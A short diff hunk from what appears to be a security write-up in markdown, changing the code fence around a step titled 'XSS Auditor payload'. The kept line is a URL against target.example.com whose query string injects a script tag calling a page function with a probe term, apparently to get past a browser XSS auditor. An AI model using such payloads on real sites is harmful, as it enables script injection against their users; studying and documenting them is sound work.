@@ -60,7 +60,7 @@ setTimeout(() => {
 
 ### Step 4: XSS Auditor payload
 
-```
+```text
 https://target.example.com/search?uid=invalid&num=1&q=<probe_term>&x=<script>if (window['_OC_registerHover']){_OC_registerHover({"title":"<probe_term>"
 ```
 
